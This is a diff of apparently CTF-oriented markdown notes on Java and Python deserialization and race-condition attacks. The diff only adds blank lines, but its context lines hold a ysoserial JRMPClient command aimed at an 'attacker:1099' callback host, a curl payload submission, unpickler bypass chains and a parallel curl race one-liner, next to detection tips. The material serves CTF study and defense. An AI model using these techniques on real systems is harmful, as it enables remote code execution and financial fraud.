@@ -3,6 +3,7 @@
 For core injection attacks (SQLi, SSTI, SSRF, XXE, command injection), see [server-side.md](server-side.md).
 
 ## Table of Contents
+
 - [Java Deserialization (ysoserial)](#java-deserialization-ysoserial)
 - [Python Pickle Deserialization](#python-pickle-deserialization)
 - [Race Conditions (TOCTOU)](#race-conditions-toctou)
@@ -16,6 +17,7 @@ For core injection attacks (SQLi, SSTI, SSRF, XXE, command injection), see [serv
 **Pattern:** Java apps using `ObjectInputStream.readObject()` on untrusted input. Serialized Java objects in cookies, POST bodies, or ViewState (base64-encoded, starts with `rO0AB` or hex `aced0005`).
 
 **Detection:**
+
 - Base64 decode suspicious blobs — Java serialized data starts with magic bytes `AC ED 00 05`
 - Search for `ObjectInputStream`, `readObject`, `readUnshared` in source
 - Content-Type `application/x-java-serialized-object`
@@ -44,6 +46,7 @@ curl -X POST http://target/api -H 'Content-Type: application/x-java-serialized-o
 ```
 
 **Bypass filters:**
+
 - If `ObjectInputStream` subclass blocklists specific classes, try alternative chains
 - `ysoserial-modified` and `GadgetProbe` enumerate available gadget classes
 - JNDI injection (Java Naming and Directory Interface): `java -jar ysoserial.jar JRMPClient 'attacker:1099'` + `marshalsec` JNDI server
@@ -56,6 +59,7 @@ curl -X POST http://target/api -H 'Content-Type: application/x-java-serialized-o
 **Pattern:** Python apps deserializing untrusted data with `pickle.loads()`, `pickle.load()`, or `shelve`. Common in Flask/Django session cookies, cached objects, ML model files (`.pkl`), Redis-stored objects.
 
 **Detection:**
+
 - Base64 blobs containing `\x80\x04\x95` (pickle protocol 4) or `\x80\x05\x95` (protocol 5)
 - Source code: `pickle.loads()`, `pickle.load()`, `_pickle`, `shelve.open()`, `joblib.load()`, `torch.load()`
 - Flask sessions with `pickle` serializer (vs default `json`)
@@ -84,6 +88,7 @@ class ExecRCE:
 ```
 
 **Bypass restricted unpicklers:**
+
 - `RestrictedUnpickler` may allowlist specific modules — chain through allowed classes
 - If `builtins` allowed: `(__builtins__.__import__, ('os',))` then chain `.system()`
 - YAML deserialization (`yaml.load()` without `Loader=SafeLoader`) has similar RCE via `!!python/object/apply:os.system`
@@ -115,6 +120,7 @@ asyncio.run(race('http://target/api/transfer',
 ```
 
 **Common CTF race condition targets:**
+
 - **Double-spend / balance bypass:** Transfer or purchase endpoint checked `if balance >= amount` → send 50 simultaneous transfers, all see original balance
 - **Coupon/code reuse:** Single-use codes validated then marked used → redeem simultaneously before mark
 - **Registration uniqueness:** `if not user_exists(name)` → register same username concurrently, one overwrites the other (admin account takeover)
@@ -128,6 +134,7 @@ seq 50 | parallel -j50 curl -s -X POST http://target/api/redeem \
 ```
 
 **Detection in source code:**
+
 - Non-atomic read-then-write patterns without locks/transactions
 - `SELECT ... UPDATE` without `FOR UPDATE` or serializable isolation
 - File operations: `if os.path.exists()` then `open()` (classic TOCTOU)
